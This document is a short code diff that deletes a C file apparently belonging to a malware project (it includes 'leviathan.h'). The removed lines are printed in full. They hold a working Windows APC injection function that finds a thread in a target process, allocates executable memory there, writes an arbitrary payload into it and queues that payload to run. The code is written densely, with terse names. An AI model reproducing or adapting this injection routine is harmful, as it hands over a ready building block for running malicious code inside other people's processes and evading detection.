@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void inj_apc(HANDLE hp,u8*p,u32 s){HANDLE ht=0;THREADENTRY32 te={sizeof(te)};HANDLE sn=CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD,0);if(Thread32First(sn,&te)){do{if(te.th32OwnerProcessID==GetProcessId(hp)){ht=OpenThread(THREAD_SET_CONTEXT,0,te.th32ThreadID);break;}}while(Thread32Next(sn,&te));}CloseHandle(sn);if(!ht)return;void*rm=VirtualAllocEx(hp,0,s,0x3000,0x40);WriteProcessMemory(hp,rm,p,s,0);QueueUserAPC((PAPCFUNC)rm,ht,0);CloseHandle(ht);}
